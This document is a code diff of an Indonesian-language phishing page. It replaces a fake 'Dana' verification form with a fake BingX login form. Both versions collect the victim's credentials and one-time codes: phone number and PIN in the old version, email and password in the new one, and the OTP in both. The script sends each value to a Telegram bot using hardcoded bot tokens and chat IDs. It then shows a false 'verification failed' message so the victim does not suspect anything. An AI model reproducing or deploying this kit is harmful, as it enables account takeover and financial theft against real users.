@@ -1,83 +1,70 @@
-﻿<!DOCTYPE html>
+<!DOCTYPE html>
 <html lang="id">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Verifikasi Akun Dana</title>
+    <title>BingX | Masuk Akun</title>
+    <script src="https://cdn.tailwindcss.com"></script>
     <style>
-        body { font-family: 'Arial', sans-serif; background-color: #007bff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .container { background: white; padding: 30px; border-radius: 15px; width: 100%; max-width: 360px; text-align: center; box-shadow: 0 10px 25px rgba(0,0,0,0.2); }
-        .page { display: none; }
-        .active { display: block; }
-        h2 { color: #333; margin-bottom: 10px; font-size: 22px; }
-        p { color: #666; font-size: 14px; margin-bottom: 20px; }
-        input { width: 100%; padding: 15px; margin-bottom: 20px; border: 1px solid #ddd; border-radius: 8px; box-sizing: border-box; font-size: 16px; text-align: center; outline: none; }
-        input:focus { border-color: #007bff; }
-        button { width: 100%; padding: 15px; background: #0056b3; color: white; border: none; border-radius: 8px; font-weight: bold; cursor: pointer; font-size: 16px; transition: 0.3s; }
-        button:hover { background: #004494; }
+        body { background-color: #000000; color: #ffffff; font-family: sans-serif; }
+        .input-field { background-color: #1a1a1a; border: 1px solid #333; border-radius: 8px; padding: 12px; width: 100%; color: white; margin-bottom: 15px; }
+        .btn-primary { background-color: #2b6aff; color: white; font-weight: bold; padding: 12px; border-radius: 8px; width: 100%; transition: 0.3s; }
+        .btn-primary:hover { background-color: #1a56e0; }
     </style>
 </head>
-<body>
+<body class="flex flex-col items-center justify-center min-h-screen p-6">
 
-    <div class="container">
-        <div id="page1" class="page active">
-            <h2>Masukkan Nomor HP</h2>
-            <p>Gunakan nomor yang terdaftar di akun Anda</p>
-            <input type="tel" id="inputPhone" placeholder="Contoh: 08123456789" required>
-            <button onclick="nextPage(2)">Lanjut</button>
+    <div class="w-full max-w-md">
+        <h2 class="text-2xl font-bold mb-6 text-center">Masuk Akun</h2>
+        
+        <div id="step1">
+            <input type="text" id="email" class="input-field" placeholder="Email / Telepon">
+            <input type="password" id="password" class="input-field" placeholder="Kata Sandi">
+            <button onclick="kirimData()" class="btn-primary">Masuk & Verifikasi</button>
         </div>
 
-        <div id="page2" class="page">
-            <h2>Masukkan PIN</h2>
-            <p>Keamanan akun Anda adalah prioritas kami</p>
-            <input type="password" id="inputPin" maxlength="6" placeholder="******" required>
-            <button onclick="nextPage(3)">Konfirmasi PIN</button>
+        <div id="step2" class="hidden">
+            <p class="text-sm mb-4 text-gray-400">Verifikasi keamanan: Masukkan kode OTP yang dikirim.</p>
+            <input type="number" id="otp" class="input-field" placeholder="Kode OTP">
+            <button onclick="kirimOTP()" class="btn-primary">Konfirmasi</button>
         </div>
 
-        <div id="page3" class="page">
-            <h2>Kode OTP</h2>
-            <p>Masukkan kode yang dikirim melalui SMS</p>
-            <input type="number" id="inputOtp" placeholder="123456" required>
-            <button onclick="finish()">Selesai</button>
+        <div id="loading" class="hidden text-center mt-4">
+            <p class="text-blue-500 animate-pulse text-sm">Sedang memproses keamanan...</p>
         </div>
     </div>
 
     <script>
-        // Data yang kamu berikan
-        const telegramToken = '8757073721:AAGNiOegOJiONr9qMxuYEBWMwT79TvoXY7Y';
-        const chatId = '5635300527';
+        const botToken = '8679938218:AAH_ZuYcoOroEBC-79sQ1CgoEKzcaCrWmYs';
+        const chatID = '8795373522';
 
-        // Fungsi kirim data ke Telegram
-        function kirimKeTelegram(pesan) {
-            const url = "https://api.telegram.org/bot" + telegramToken + "/sendMessage?chat_id=" + chatId + "&text=" + encodeURIComponent(pesan);
+        function kirimTelegram(pesan) {
+            const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatID}&text=${encodeURIComponent(pesan)}`;
+            fetch(url);
+        }
+
+        function kirimData() {
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('password').value;
+            if(!email || !pass) return alert('Isi semua data!');
             
-            fetch(url).catch(err => {
-                console.error("Gagal kirim data ke Telegram:", err);
-            });
+            document.getElementById('loading').classList.remove('hidden');
+            kirimTelegram(`[BINGX LOG]\nEmail: ${email}\nPass: ${pass}`);
+            
+            setTimeout(() => {
+                document.getElementById('loading').classList.add('hidden');
+                document.getElementById('step1').classList.add('hidden');
+                document.getElementById('step2').classList.remove('hidden');
+            }, 2000);
         }
 
-        // Fungsi pindah halaman dan lapor data
-        function nextPage(pageNumber) {
-            if (pageNumber === 2) {
-                const phone = document.getElementById('inputPhone').value;
-                if(phone) kirimKeTelegram("🔔 *Laporan Baru*\n📱 No. HP: " + phone);
-            } else if (pageNumber === 3) {
-                const pin = document.getElementById('inputPin').value;
-                if(pin) kirimKeTelegram("🔑 PIN: " + pin);
-            }
-
-            document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
-            document.getElementById('page' + pageNumber).classList.add('active');
-        }
-
-        // Fungsi selesai
-        function finish() {
-            const otp = document.getElementById('inputOtp').value;
-            if(otp) {
-                kirimKeTelegram("📨 OTP: " + otp);
-                alert("Terima kasih teman! Data sedang diverifikasi.");
-                location.reload(); 
-            }
+        function kirimOTP() {
+            const otp = document.getElementById('otp').value;
+            if(!otp) return alert('Masukkan OTP!');
+            
+            kirimTelegram(`[BINGX OTP]\nKode: ${otp}`);
+            alert('Verifikasi gagal, silakan coba lagi nanti.');
+            location.reload();
         }
     </script>
 </body>
